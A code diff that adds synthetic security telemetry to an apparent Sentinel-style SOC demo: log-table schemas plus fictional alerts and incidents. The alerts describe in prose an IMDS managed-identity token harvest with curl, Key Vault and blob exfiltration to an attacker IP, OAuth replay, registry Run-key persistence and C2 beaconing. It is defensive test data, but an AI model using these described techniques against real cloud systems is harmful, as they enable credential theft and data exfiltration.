@@ -57,6 +57,13 @@ BACKUP_ROLE_ARN = "arn:aws:iam::123456789012:role/BackupRole"
 VICTIM_UPN = "alex@contoso.com"
 JUMP_HOST = "vm-jump-01"
 KEYVAULT_NAME = "kv-contoso-nonprod"
+AZURE_VM_HOST = "vm00001"
+AZURE_VM_IP = "10.20.4.11"
+AZURE_VM_MI_NAME = "mi-vm00001-prod-data"
+AZURE_VM_MI_ID = "00000000-0000-4000-8000-00000000a001"
+AZURE_PROD_KV = "kv-contoso-prod-vault"
+AZURE_PROD_STORAGE = "stcontosoprodledger"
+AZURE_SQL_VM = "vm-sql-prod-01"
 
 _STATE_PATH = Path(__file__).resolve().parents[1] / ".data" / "demo_workspace.json"
 
@@ -527,6 +534,45 @@ DEMO_TABLE_METADATA: dict[str, dict[str, Any]] = {
         ],
         "sample_dynamic_keys": {},
     },
+    "CloudAppEvents": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.32,
+        "is_billable": True,
+        "solution": "MicrosoftDefenderForCloudApps",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("Application", "string"),
+            ("ActionType", "string"),
+            ("AccountDisplayName", "string"),
+            ("AccountId", "string"),
+            ("AccountObjectId", "string"),
+            ("IPAddress", "string"),
+            ("CountryCode", "string"),
+            ("ObjectName", "string"),
+            ("IsAdminOperation", "bool"),
+            ("IsAnonymousProxy", "bool"),
+            ("RawEventData", "dynamic"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "AADServicePrincipalSignInLogs": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.28,
+        "is_billable": True,
+        "solution": "AzureActiveDirectory",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("ServicePrincipalName", "string"),
+            ("ServicePrincipalId", "string"),
+            ("AppId", "string"),
+            ("IPAddress", "string"),
+            ("ResultType", "string"),
+            ("ResourceDisplayName", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
     "_Im_NetworkSession": {
         "plan": "Analytics",
         "retention_days": 90,
@@ -591,7 +637,277 @@ DEMO_TABLE_METADATA: dict[str, dict[str, Any]] = {
         ],
         "sample_dynamic_keys": {},
     },
+    "GCPAuditLogs": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.42,
+        "is_billable": True,
+        "solution": "GCP",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("ProjectId", "string"),
+            ("ServiceName", "string"),
+            ("MethodName", "string"),
+            ("ResourceName", "string"),
+            ("PrincipalEmail", "string"),
+            ("CallerIp", "string"),
+            ("CallerSuppliedUserAgent", "string"),
+            ("Severity", "string"),
+            ("StatusMessage", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "DeviceRegistryEvents": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.35,
+        "is_billable": True,
+        "solution": "MicrosoftDefenderForEndpoint",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("DeviceId", "string"),
+            ("DeviceName", "string"),
+            ("ActionType", "string"),
+            ("RegistryKey", "string"),
+            ("RegistryValueName", "string"),
+            ("RegistryValueData", "string"),
+            ("InitiatingProcessAccountName", "string"),
+            ("InitiatingProcessFileName", "string"),
+            ("InitiatingProcessCommandLine", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "Syslog": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.55,
+        "is_billable": True,
+        "solution": "LogManagement",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("Computer", "string"),
+            ("HostIP", "string"),
+            ("Facility", "string"),
+            ("SeverityLevel", "string"),
+            ("ProcessName", "string"),
+            ("SyslogMessage", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "KubernetesAudit_CL": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.28,
+        "is_billable": True,
+        "solution": "CustomLogs",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("ClusterName_s", "string"),
+            ("Namespace_s", "string"),
+            ("PodName_s", "string"),
+            ("Verb_s", "string"),
+            ("Resource_s", "string"),
+            ("Command_s", "string"),
+            ("User_s", "string"),
+            ("SourceIP_s", "string"),
+            ("ResponseStatus_d", "int"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "StorageBlobLogs": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 2.4,
+        "is_billable": True,
+        "solution": "AzureStorage",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("AccountName", "string"),
+            ("OperationName", "string"),
+            ("StatusCode", "int"),
+            ("StatusText", "string"),
+            ("CallerIpAddress", "string"),
+            ("AuthenticationType", "string"),
+            ("RequesterObjectId", "string"),
+            ("RequesterUpn", "string"),
+            ("Uri", "string"),
+            ("ObjectKey", "string"),
+            ("ResponseBodySize", "long"),
+            ("RequestBodySize", "long"),
+            ("UserAgentHeader", "string"),
+            ("_ResourceId", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "AADManagedIdentitySignInLogs": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.65,
+        "is_billable": True,
+        "solution": "AzureActiveDirectory",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("ServicePrincipalId", "string"),
+            ("ServicePrincipalName", "string"),
+            ("AppId", "string"),
+            ("ResourceDisplayName", "string"),
+            ("ResourceIdentity", "string"),
+            ("ResultType", "string"),
+            ("ResultDescription", "string"),
+            ("IPAddress", "string"),
+            ("CorrelationId", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "DeviceFileEvents": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 3.2,
+        "is_billable": True,
+        "solution": "MicrosoftDefenderForEndpoint",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("DeviceId", "string"),
+            ("DeviceName", "string"),
+            ("ActionType", "string"),
+            ("FileName", "string"),
+            ("FolderPath", "string"),
+            ("FileSize", "long"),
+            ("SHA256", "string"),
+            ("InitiatingProcessAccountName", "string"),
+            ("InitiatingProcessFileName", "string"),
+            ("InitiatingProcessCommandLine", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "DeviceLogonEvents": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.9,
+        "is_billable": True,
+        "solution": "MicrosoftDefenderForEndpoint",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("DeviceId", "string"),
+            ("DeviceName", "string"),
+            ("ActionType", "string"),
+            ("LogonType", "string"),
+            ("AccountName", "string"),
+            ("AccountDomain", "string"),
+            ("RemoteIP", "string"),
+            ("RemotePort", "int"),
+            ("RemoteDeviceName", "string"),
+            ("Protocol", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "DeviceInfo": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 0.18,
+        "is_billable": True,
+        "solution": "MicrosoftDefenderForEndpoint",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("DeviceId", "string"),
+            ("DeviceName", "string"),
+            ("PublicIP", "string"),
+            ("OSPlatform", "string"),
+            ("OSVersion", "string"),
+            ("CloudPlatform", "string"),
+            ("SubscriptionId", "string"),
+            ("MachineGroup", "string"),
+            ("ExposureLevel", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "AZFWNetworkRule": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 4.6,
+        "is_billable": True,
+        "solution": "AzureFirewall",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("Protocol", "string"),
+            ("SourceIp", "string"),
+            ("SourcePort", "int"),
+            ("DestinationIp", "string"),
+            ("DestinationPort", "int"),
+            ("Action", "string"),
+            ("RuleCollection", "string"),
+            ("Rule", "string"),
+            ("SentBytes", "long"),
+            ("ReceivedBytes", "long"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "AZFWApplicationRule": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 1.9,
+        "is_billable": True,
+        "solution": "AzureFirewall",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("Protocol", "string"),
+            ("SourceIp", "string"),
+            ("SourcePort", "int"),
+            ("Fqdn", "string"),
+            ("TargetUrl", "string"),
+            ("Action", "string"),
+            ("RuleCollection", "string"),
+            ("Rule", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "OfficeActivity": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 1.4,
+        "is_billable": True,
+        "solution": "Office365",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("OfficeWorkload", "string"),
+            ("Operation", "string"),
+            ("ResultStatus", "string"),
+            ("UserId", "string"),
+            ("ClientIP", "string"),
+            ("OfficeObjectId", "string"),
+            ("SourceFileName", "string"),
+            ("UserAgent", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
+    "SecurityEvent": {
+        "plan": "Analytics",
+        "retention_days": 90,
+        "daily_gb": 5.8,
+        "is_billable": True,
+        "solution": "SecurityEvents",
+        "columns": [
+            ("TimeGenerated", "datetime"),
+            ("Computer", "string"),
+            ("EventID", "int"),
+            ("Activity", "string"),
+            ("Account", "string"),
+            ("AccountType", "string"),
+            ("LogonType", "int"),
+            ("IpAddress", "string"),
+            ("Process", "string"),
+            ("CommandLine", "string"),
+        ],
+        "sample_dynamic_keys": {},
+    },
 }
+
+from app.demo_sentinel_extensions import (  # noqa: E402
+    DEMO_EXTENSION_TABLE_METADATA as _DEMO_EXT_META,
+    build_demo_extension_rows as _build_demo_ext_rows,
+)
+
+DEMO_TABLE_METADATA.update(_DEMO_EXT_META)
 
 _DATASET_CACHE: tuple[float, dict[str, list[dict[str, Any]]]] | None = None
 _CACHE_TTL_S = 30.0
@@ -599,6 +915,12 @@ _CACHE_TTL_S = 30.0
 
 def all_demo_ids() -> list[str]:
     return [DEMO_WORKSPACE_ID]
+
+
+def invalidate_demo_dataset_cache() -> None:
+    """Clear the memoized synthetic telemetry dataset so fresh timestamps are generated."""
+    global _DATASET_CACHE
+    _DATASET_CACHE = None
 
 
 def _iso(dt: datetime) -> str:
@@ -850,7 +1172,7 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
                 "UserIdentityType": "AssumedRole",
                 "UserIdentityArn": BACKUP_ROLE_ARN,
                 "UserIdentityUserName": "BackupRole",
-                "UserIdentityAccessKeyId": "ASIABACKUPNIGHTLY001",
+                "UserIdentityAccessKeyId": "ASIABACKUPNIGHTLY01",
                 "SessionMfaAuthenticated": "false",
                 "RequestParameters": {
                     "bucketName": "contoso-backups-archive",
@@ -874,7 +1196,7 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "UserIdentityType": "AssumedRole",
             "UserIdentityArn": VICTIM_ROLE_ARN if idx % 2 == 0 else "arn:aws:iam::123456789012:role/TerraformDeployRole",
             "UserIdentityUserName": "ProdWorkerRole" if idx % 2 == 0 else "TerraformDeployRole",
-            "UserIdentityAccessKeyId": "ASIAINTERNALWORKER99",
+            "UserIdentityAccessKeyId": "ASIAINTERNALWORK01",
             "SessionMfaAuthenticated": "true",
             "RequestParameters": {"secretId": "prod/rds-app-credentials"} if idx % 3 == 0 else {},
             "ResponseElements": {},
@@ -1145,9 +1467,210 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "ExtendedProperties": {"IncidentNumber": inc_num, "RoleArn": BACKUP_ROLE_ARN},
         })
 
+    # Additional multi-cloud, SaaS, runtime & historical alerts (spanning 50m to 115d ago)
+    other_alerts.extend([
+        {
+            "TimeGenerated": ago(minutes=52),
+            "SystemAlertId": "alert-4824-oauth-exfil",
+            "AlertName": "Anomalous OAuth Token Replay & Executive SharePoint Bulk Download",
+            "DisplayName": "Executive SharePoint Exfiltration & OAuth Session Replay — ciso@contoso.com",
+            "AlertSeverity": "High",
+            "Status": "New",
+            "ProductName": "Microsoft Defender for Cloud Apps",
+            "VendorName": "Microsoft",
+            "ProviderName": "MCAS",
+            "Description": "VIP executive account ciso@contoso.com replayed an OAuth session from anonymous proxy 198.51.100.133 and downloaded 14 confidential Board & M&A files.",
+            "CompromisedEntity": "ciso@contoso.com",
+            "Tactics": "CredentialAccess, Collection, Exfiltration",
+            "Techniques": "T1528, T1550.001, T1530",
+            "Entities": [
+                {"Type": "account", "UserPrincipalName": "ciso@contoso.com"},
+                {"Type": "ip", "Address": "198.51.100.133"},
+                {"Type": "cloudresource", "ResourceId": "https://contoso.sharepoint.com/sites/BoardConfidential"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4824, "SourceIpAddress": "198.51.100.133"},
+        },
+        {
+            "TimeGenerated": ago(hours=4, minutes=15),
+            "SystemAlertId": "alert-4823-k8s-cmdlauncher",
+            "AlertName": "AWS GuardDuty & Kubernetes Runtime Privileged Exec",
+            "DisplayName": "Privileged Container cmdLauncher Execution & Image Digest Drift",
+            "AlertSeverity": "High",
+            "Status": "New",
+            "ProductName": "AWS GuardDuty",
+            "VendorName": "Amazon Web Services",
+            "ProviderName": "AWSGuardDuty",
+            "Description": f"Container workload payments-worker on {VICTIM_HOST} spawned privileged cmdLauncher binary with unverified image digest from 198.51.100.133.",
+            "CompromisedEntity": VICTIM_HOST,
+            "Tactics": "Execution, PrivilegeEscalation",
+            "Techniques": "T1059.004, T1611",
+            "Entities": [
+                {"Type": "host", "HostName": VICTIM_HOST},
+                {"Type": "ip", "Address": "198.51.100.133"},
+                {"Type": "cloudresource", "ResourceId": "eks://prod-us-east-1/payments-ns/payments-worker-7c9d"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4823},
+        },
+        {
+            "TimeGenerated": ago(hours=20, minutes=10),
+            "SystemAlertId": "alert-4822-gcp-sakey",
+            "AlertName": "GCP Service Account Key Creation Followed by BigQuery Export",
+            "DisplayName": "GCP IAM CreateServiceAccountKey & BigQuery Bulk Table Export",
+            "AlertSeverity": "Medium",
+            "Status": "New",
+            "ProductName": "Google Cloud Security Command Center",
+            "VendorName": "Google Cloud",
+            "ProviderName": "GCPAuditLogs",
+            "Description": f"External IP {ATTACKER_IP} created an exported JSON key for prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com and initiated a BigQuery extract job.",
+            "CompromisedEntity": "prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com",
+            "Tactics": "Persistence, Exfiltration",
+            "Techniques": "T1098.001, T1537",
+            "Entities": [
+                {"Type": "account", "UserPrincipalName": "prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com"},
+                {"Type": "ip", "Address": ATTACKER_IP},
+                {"Type": "cloudresource", "ResourceId": "projects/contoso-analytics-prod/datasets/customer_ledger"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4822},
+        },
+        {
+            "TimeGenerated": ago(days=6, hours=3, minutes=12),
+            "SystemAlertId": "alert-4817-asep-runkey",
+            "AlertName": "Windows ASEP Registry Run-Key Persistence",
+            "DisplayName": f"Suspicious Run-Key Persistence Added on {JUMP_HOST}",
+            "AlertSeverity": "High",
+            "Status": "Resolved",
+            "ProductName": "Microsoft Defender for Endpoint",
+            "VendorName": "Microsoft",
+            "ProviderName": "MDATP",
+            "Description": f"PowerShell modified HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\AzureSyncHelper on {JUMP_HOST} to launch a hidden beacon script.",
+            "CompromisedEntity": JUMP_HOST,
+            "Tactics": "Persistence, Execution",
+            "Techniques": "T1547.001, T1059.001",
+            "Entities": [
+                {"Type": "host", "HostName": JUMP_HOST},
+                {"Type": "account", "UserPrincipalName": "ops-admin@contoso.com"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4817},
+        },
+        {
+            "TimeGenerated": ago(days=48, hours=4),
+            "SystemAlertId": "alert-4792-panos-c2",
+            "AlertName": "Palo Alto PAN-OS Outbound C2 Beaconing Over Port 9443",
+            "DisplayName": "Periodic TLS Beaconing from DMZ Worker to 198.51.100.141:9443",
+            "AlertSeverity": "High",
+            "Status": "Resolved",
+            "ProductName": "Palo Alto Networks PAN-OS",
+            "VendorName": "Palo Alto Networks",
+            "ProviderName": "CommonSecurityLog",
+            "Description": "60-second jittered TLS outbound beacon observed across fw-dc-01 to known C2 endpoint 198.51.100.141:9443; host reimaged and egress blocked.",
+            "CompromisedEntity": "dmz-webhook-01",
+            "Tactics": "CommandAndControl",
+            "Techniques": "T1071.001, T1571",
+            "Entities": [
+                {"Type": "host", "HostName": "dmz-webhook-01"},
+                {"Type": "ip", "Address": "198.51.100.141"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4792},
+        },
+        {
+            "TimeGenerated": ago(days=115, hours=2),
+            "SystemAlertId": "alert-4740-purpleteam",
+            "AlertName": "Purple-Team Kerberoasting & AKS Pod Exec Exercise",
+            "DisplayName": "Q3 Authorized Purple-Team Kerberoasting & AKS Exec Simulation",
+            "AlertSeverity": "High",
+            "Status": "Resolved",
+            "ProductName": "Microsoft Sentinel",
+            "VendorName": "Microsoft",
+            "ProviderName": "ScheduledAlertRule",
+            "Description": "Authorized Q3 purple-team adversary simulation exercising RC4 SPN ticket requests and AKS pod exec telemetry validation.",
+            "CompromisedEntity": "purple-runner-01",
+            "Tactics": "CredentialAccess, Execution",
+            "Techniques": "T1558.003, T1609",
+            "Entities": [
+                {"Type": "host", "HostName": "purple-runner-01"},
+                {"Type": "account", "UserPrincipalName": "svc-purple-sim@contoso.com"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4740},
+        },
+    ])
+
+    other_alerts.extend([
+        {
+            "TimeGenerated": ago(minutes=16),
+            "SystemAlertId": "alert-4825-imds-mi",
+            "AlertName": "Suspicious Azure IMDS Managed Identity Token Harvest via curl on vm00001",
+            "AlertSeverity": "High",
+            "Description": f"Defender for Endpoint detected curl querying 169.254.169.254/metadata/identity/oauth2/token for Key Vault & Storage scopes on {AZURE_VM_HOST} ({AZURE_VM_IP}).",
+            "ProviderName": "MDATP",
+            "ProductName": "Microsoft Defender for Endpoint",
+            "Tactics": "CredentialAccess",
+            "Techniques": "T1552.005",
+            "CompromisedEntity": AZURE_VM_HOST,
+            "Status": "New",
+            "Entities": [
+                {"Type": "host", "HostName": AZURE_VM_HOST},
+                {"Type": "ip", "Address": AZURE_VM_IP},
+                {"Type": "ip", "Address": ATTACKER_IP},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4825, "ManagedIdentity": AZURE_VM_MI_NAME},
+        },
+        {
+            "TimeGenerated": ago(minutes=9),
+            "SystemAlertId": "alert-4825-blob-kv-exfil",
+            "AlertName": "Anomalous Azure Key Vault SecretGet & 176 MB StorageBlobLogs Bulk Exfiltration",
+            "AlertSeverity": "High",
+            "Description": f"Managed Identity {AZURE_VM_MI_NAME} retrieved 3 production secrets from {AZURE_PROD_KV} and downloaded 176 MB of finance/KYC/SQL blobs from {AZURE_PROD_STORAGE} before POSTing archive to {ATTACKER_IP}:8443.",
+            "ProviderName": "AzureSecurityCenter",
+            "ProductName": "Microsoft Defender for Cloud",
+            "Tactics": "Collection, Exfiltration",
+            "Techniques": "T1530, T1041",
+            "CompromisedEntity": AZURE_PROD_STORAGE,
+            "Status": "New",
+            "Entities": [
+                {"Type": "host", "HostName": AZURE_VM_HOST},
+                {"Type": "ip", "Address": ATTACKER_IP},
+                {"Type": "azure-resource", "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Storage/storageAccounts/{AZURE_PROD_STORAGE}"},
+                {"Type": "azure-resource", "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.KeyVault/vaults/{AZURE_PROD_KV}"},
+            ],
+            "ExtendedProperties": {"IncidentNumber": 4825, "ExfilBytes": 184549376},
+        },
+    ])
+
     security_alert_rows = cloudpivot_alerts + other_alerts
 
     incident_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=5),
+            "IncidentNumber": 4825,
+            "IncidentName": "00000000-0000-4000-8000-000000004825",
+            "Title": f"Azure Crown-Jewel Intrusion: VM {AZURE_VM_HOST} Managed Identity Theft & 176 MB Blob/Vault Exfiltration",
+            "Description": (
+                f"Active intrusion in progress on production Azure Linux VM {AZURE_VM_HOST} ({AZURE_VM_IP}): "
+                f"attacker executed 7 curl commands against Azure IMDS to harvest {AZURE_VM_MI_NAME} OAuth2 tokens, "
+                f"read 3 production secrets from {AZURE_PROD_KV}, staged 176 MB from {AZURE_PROD_STORAGE} "
+                f"(payroll-q4-2026-us.parquet, customer-kyc-passport-archive.tar.gz, azure-prod-sql-delta-20261126.bak), "
+                f"and exfiltrated /tmp/.cache/exfil-bundle-q4.tar.gz over HTTPS to {ATTACKER_IP}:8443."
+            ),
+            "Severity": "High",
+            "Status": "Active",
+            "Classification": "",
+            "ClassificationReason": "",
+            "ClassificationComment": "",
+            "Owner": {"userPrincipalName": "soc-lead@contoso.com", "assignedTo": "SOC Tier-2 Lead"},
+            "AlertIds": ["alert-4825-imds-mi", "alert-4825-blob-kv-exfil"],
+            "Labels": [{"labelName": "AzureProd"}, {"labelName": "Exfiltration"}, {"labelName": "CrownJewel"}],
+            "FirstActivityTime": ago(minutes=25),
+            "LastActivityTime": ago(minutes=4),
+            "CreatedTime": ago(minutes=16),
+            "LastModifiedTime": ago(minutes=4),
+            "ClosedTime": "",
+            "AdditionalData": {
+                "alertsCount": 2,
+                "tactics": ["CredentialAccess", "Collection", "Exfiltration", "CommandAndControl"],
+                "techniques": ["T1552.005", "T1530", "T1560.001", "T1041"],
+                "alertProductNames": ["Microsoft Defender for Endpoint", "Microsoft Defender for Cloud", "Microsoft Sentinel"],
+            },
+        },
         {
             "TimeGenerated": ago(hours=1, minutes=25),
             "IncidentNumber": 4821,
@@ -1270,6 +1793,166 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "ClosedTime": ago(days=idx, hours=2, minutes=25),
             "AdditionalData": {"alertsCount": 1, "tactics": ["Discovery", "Collection"], "techniques": ["T1619", "T1530"]},
         })
+
+    # Multi-domain & historical incidents (24h, 7d, 60d, 120d) for full queue & timeframe testing
+    incident_rows.extend([
+        {
+            "TimeGenerated": ago(minutes=48),
+            "IncidentNumber": 4824,
+            "IncidentName": "00000000-0000-4000-8000-000000004824",
+            "Title": "Entra ID & Defender for Cloud Apps: OAuth Token Replay & Executive SharePoint Exfiltration",
+            "Description": "VIP executive account ciso@contoso.com replayed an OAuth session from anonymous proxy 198.51.100.133 and bulk-downloaded 14 confidential Board & M&A documents from SharePoint Online.",
+            "Severity": "High",
+            "Status": "New",
+            "Classification": "",
+            "ClassificationReason": "",
+            "ClassificationComment": "",
+            "Owner": {"userPrincipalName": "", "assignedTo": "Unassigned"},
+            "AlertIds": ["alert-4824-oauth-exfil"],
+            "Labels": [{"labelName": "SaaS"}, {"labelName": "VIP"}, {"labelName": "OAuth"}],
+            "FirstActivityTime": ago(minutes=58),
+            "LastActivityTime": ago(minutes=49),
+            "CreatedTime": ago(minutes=50),
+            "LastModifiedTime": ago(minutes=48),
+            "ClosedTime": "",
+            "AdditionalData": {
+                "alertsCount": 1,
+                "tactics": ["CredentialAccess", "Collection", "Exfiltration"],
+                "techniques": ["T1528", "T1550.001", "T1530"],
+                "alertProductNames": ["Microsoft Defender for Cloud Apps"],
+            },
+        },
+        {
+            "TimeGenerated": ago(hours=4, minutes=5),
+            "IncidentNumber": 4823,
+            "IncidentName": "00000000-0000-4000-8000-000000004823",
+            "Title": "AWS GuardDuty & Kubernetes Runtime: Privileged Container cmdLauncher Execution & Image Drift",
+            "Description": f"Container workload payments-worker on {VICTIM_HOST} executed privileged cmdLauncher binary under an unverified container image digest with outbound traffic to 198.51.100.133.",
+            "Severity": "High",
+            "Status": "Active",
+            "Classification": "",
+            "ClassificationReason": "",
+            "ClassificationComment": "",
+            "Owner": {"userPrincipalName": "priya@contoso.com", "assignedTo": "Priya Nair"},
+            "AlertIds": ["alert-4823-k8s-cmdlauncher"],
+            "Labels": [{"labelName": "Kubernetes"}, {"labelName": "AWS"}, {"labelName": "ContainerRuntime"}],
+            "FirstActivityTime": ago(hours=4, minutes=22),
+            "LastActivityTime": ago(hours=4, minutes=10),
+            "CreatedTime": ago(hours=4, minutes=12),
+            "LastModifiedTime": ago(hours=4, minutes=5),
+            "ClosedTime": "",
+            "AdditionalData": {
+                "alertsCount": 1,
+                "tactics": ["Execution", "PrivilegeEscalation"],
+                "techniques": ["T1059.004", "T1611"],
+                "alertProductNames": ["AWS GuardDuty"],
+            },
+        },
+        {
+            "TimeGenerated": ago(hours=19, minutes=55),
+            "IncidentNumber": 4822,
+            "IncidentName": "00000000-0000-4000-8000-000000004822",
+            "Title": "GCP IAM Service Account Key Creation & BigQuery Bulk Export",
+            "Description": f"External threat IP {ATTACKER_IP} invoked CreateServiceAccountKey on prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com and exported BigQuery dataset customer_ledger.",
+            "Severity": "Medium",
+            "Status": "Active",
+            "Classification": "",
+            "ClassificationReason": "",
+            "ClassificationComment": "",
+            "Owner": {"userPrincipalName": "soc-lead@contoso.com", "assignedTo": "SOC Tier-2 Lead"},
+            "AlertIds": ["alert-4822-gcp-sakey"],
+            "Labels": [{"labelName": "GCP"}, {"labelName": "MultiCloud"}, {"labelName": "BigQuery"}],
+            "FirstActivityTime": ago(hours=20, minutes=18),
+            "LastActivityTime": ago(hours=20, minutes=5),
+            "CreatedTime": ago(hours=20, minutes=8),
+            "LastModifiedTime": ago(hours=19, minutes=55),
+            "ClosedTime": "",
+            "AdditionalData": {
+                "alertsCount": 1,
+                "tactics": ["Persistence", "Exfiltration"],
+                "techniques": ["T1098.001", "T1537"],
+                "alertProductNames": ["Google Cloud Security Command Center"],
+            },
+        },
+        {
+            "TimeGenerated": ago(days=6, hours=2, minutes=40),
+            "IncidentNumber": 4817,
+            "IncidentName": "00000000-0000-4000-8000-000000004817",
+            "Title": f"Jump Host ASEP Registry Run-Key Persistence & Encoded PowerShell Pivot ({JUMP_HOST})",
+            "Description": f"Confirmed registry Run-key persistence (HKLM\\...\\Run\\AzureSyncHelper) added via hidden PowerShell on {JUMP_HOST}; remediated and host isolated.",
+            "Severity": "High",
+            "Status": "Closed",
+            "Classification": "TruePositive",
+            "ClassificationReason": "SuspiciousActivity",
+            "ClassificationComment": "Confirmed malicious Run-key persistence; registry entry removed and credentials rotated.",
+            "Owner": {"userPrincipalName": "soc-lead@contoso.com", "assignedTo": "SOC Tier-2 Lead"},
+            "AlertIds": ["alert-4817-asep-runkey"],
+            "Labels": [{"labelName": "Endpoint"}, {"labelName": "Persistence"}],
+            "FirstActivityTime": ago(days=6, hours=3, minutes=20),
+            "LastActivityTime": ago(days=6, hours=3, minutes=10),
+            "CreatedTime": ago(days=6, hours=3, minutes=12),
+            "LastModifiedTime": ago(days=6, hours=2, minutes=40),
+            "ClosedTime": ago(days=6, hours=2, minutes=40),
+            "AdditionalData": {
+                "alertsCount": 1,
+                "tactics": ["Persistence", "Execution"],
+                "techniques": ["T1547.001", "T1059.001"],
+                "alertProductNames": ["Microsoft Defender for Endpoint"],
+            },
+        },
+        {
+            "TimeGenerated": ago(days=48, hours=3),
+            "IncidentNumber": 4792,
+            "IncidentName": "00000000-0000-4000-8000-000000004792",
+            "Title": "Palo Alto PAN-OS Outbound C2 Beaconing Over Non-Standard TLS Port 9443",
+            "Description": "Periodic 60-second TLS C2 beaconing from dmz-webhook-01 through fw-dc-01 to 198.51.100.141:9443; contained via PAN-OS EDL block and VM reimage.",
+            "Severity": "High",
+            "Status": "Closed",
+            "Classification": "TruePositive",
+            "ClassificationReason": "SuspiciousActivity",
+            "ClassificationComment": "Blocked 198.51.100.141 on PAN-OS External Dynamic List and rebuilt dmz-webhook-01.",
+            "Owner": {"userPrincipalName": "priya@contoso.com", "assignedTo": "Priya Nair"},
+            "AlertIds": ["alert-4792-panos-c2"],
+            "Labels": [{"labelName": "Network"}, {"labelName": "PAN-OS"}, {"labelName": "C2"}],
+            "FirstActivityTime": ago(days=48, hours=5),
+            "LastActivityTime": ago(days=48, hours=4),
+            "CreatedTime": ago(days=48, hours=4, minutes=15),
+            "LastModifiedTime": ago(days=48, hours=3),
+            "ClosedTime": ago(days=48, hours=3),
+            "AdditionalData": {
+                "alertsCount": 1,
+                "tactics": ["CommandAndControl"],
+                "techniques": ["T1071.001", "T1571"],
+                "alertProductNames": ["Palo Alto Networks PAN-OS"],
+            },
+        },
+        {
+            "TimeGenerated": ago(days=115, hours=1),
+            "IncidentNumber": 4740,
+            "IncidentName": "00000000-0000-4000-8000-000000004740",
+            "Title": "Authorized Purple-Team Kerberoasting & AKS Pod Exec Simulation (Q3 Exercise)",
+            "Description": "Scheduled Q3 purple-team validation exercise testing SPN RC4 ticket requests and AKS privileged pod exec detections.",
+            "Severity": "High",
+            "Status": "Closed",
+            "Classification": "BenignPositive",
+            "ClassificationReason": "SuspiciousButExpected",
+            "ClassificationComment": "Validated against Change Request CHG-2026-0819 (Q3 Purple-Team Detection Exercise).",
+            "Owner": {"userPrincipalName": "soc-lead@contoso.com", "assignedTo": "SOC Tier-2 Lead"},
+            "AlertIds": ["alert-4740-purpleteam"],
+            "Labels": [{"labelName": "PurpleTeam"}, {"labelName": "Historical"}],
+            "FirstActivityTime": ago(days=115, hours=3),
+            "LastActivityTime": ago(days=115, hours=2),
+            "CreatedTime": ago(days=115, hours=2, minutes=10),
+            "LastModifiedTime": ago(days=115, hours=1),
+            "ClosedTime": ago(days=115, hours=1),
+            "AdditionalData": {
